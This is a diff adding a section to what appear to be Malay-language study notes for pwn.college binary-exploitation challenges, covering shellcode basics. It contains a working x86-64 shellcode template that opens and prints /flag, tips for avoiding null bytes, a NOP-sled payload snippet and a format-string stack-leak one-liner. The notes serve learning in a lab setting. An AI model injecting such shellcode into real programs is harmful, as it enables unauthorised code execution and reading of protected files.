@@ -541,3 +541,101 @@ python3 -c 'print("%p " * 20)' | ./target   # leak 20 stack values
 ### Kenapa LSB canary sentiasa 0x00?
 
 Supaya `strlen()` / `printf()` berhenti kat situ — string functions berhenti bila jumpa null byte. Kalau canary ada `\x00` di depan, string leak dari buffer tak boleh overwrite canary accidentally.
+
+---
+
+## 13. Shellcode — Basics
+
+Shellcode = raw bytes yang CPU execute terus. Kau tulis assembly, compile, extract bytes, inject ke program.
+
+**Syscall table (x86-64):** https://netacoding.com/tools/syscall-table/
+
+### Workflow
+
+```text
+1. Tulis assembly (.s file)
+2. Assemble → .o
+3. Extract .text section (raw bytes je, buang ELF header)
+4. Pipe ke program → program copy ke stack → execute
+```
+
+### Template: baca /flag dan print
+
+```asm
+; push "/flag" ke stack
+mov rax, 0x67616c662f    ; "/flag" little-endian
+push rax
+mov rdi, rsp             ; rdi = pointer ke "/flag"
+
+; open("/flag", 0, 0)
+push 2
+pop rax                  ; syscall 2 = open
+xor rsi, rsi             ; flags = 0 (O_RDONLY)
+xor rdx, rdx             ; mode = 0
+syscall                  ; fd dalam rax lepas ni
+
+; read(fd, buf, 100)
+mov rdi, rax             ; fd
+xor rax, rax             ; syscall 0 = read
+lea rsi, [rsp]           ; buffer = stack
+push 100
+pop rdx                  ; count = 100
+syscall
+
+; write(1, buf, 100)
+push 1
+pop rax                  ; syscall 1 = write
+push 1
+pop rdi                  ; fd = 1 (stdout)
+lea rsi, [rsp]           ; buffer sama
+push 100
+pop rdx
+syscall
+```
+
+### Kenapa `push/pop` bukan `mov rax, 2`?
+
+Dua sebab:
+
+**1. Avoid null bytes** — `mov rax, 2` jadi bytes `48 c7 c0 02 00 00 00` (ada `\x00`). Filter block null bytes → shellcode terpotong.
+`push 2; pop rax` → `6a 02 58` → tiada `\x00` ✓
+
+**2. Saiz shellcode** — `push/pop` = 2-3 bytes. `mov rax, imm64` = 10 bytes. Shellcode kecil = lagi senang inject.
+
+Dalam software engineering biasa, `mov rax, 2` lagi clear dan readable — saiz tak kisah. Shellcode je yang kena obsess dengan bytes.
+
+### NOP Sled (`\x90`)
+
+NOP = No Operation — CPU buat nothing, terus ke next byte. Deretan NOP sebelum shellcode dipanggil **NOP sled**.
+
+```text
+Tanpa NOP sled:
+[ shellcode ]
+  ↑ kena aim return address tepat sini — sikit offset = crash
+
+Dengan NOP sled:
+[ \x90 \x90 \x90 ... \x90 ][ shellcode ]
+  ↑ aim anywhere dalam kawasan ni — CPU gelongsor sampai shellcode
+```
+
+```python
+nop_sled = b"\x90" * 200
+shellcode = b"..."
+payload = nop_sled + shellcode
+```
+
+**Kenapa perlu?** Stack address berubah sikit tiap run (ASLR). NOP sled bagi "target area" yang lebih besar — tak perlu aim tepat-tepat.
+
+**Real world:** Kalau exploit web server atau router dari jauh, stack address exact tak diketahui. NOP sled besar (cth 10,000 bytes) tingkatkan chance return address terkena kawasan tu. Zaman 2000-an dulu NOP sled je cukup. Sekarang kena combine dengan teknik lain sebab ASLR + NX bit lebih kuat.
+
+Dalam pwn.college, program bagitahu address setiap run — NOP sled tak kritikal, tapi kena faham konsep untuk dunia sebenar.
+
+### Convert ASCII ke hex
+
+```bash
+python3 -c "print('/flag'.encode().hex())"
+# 2f666c6167
+
+# little-endian untuk push (8 bytes, LSB dulu):
+# /flag → 0x67616c662f (5 bytes, padded dengan 00 ke 8 bytes)
+```
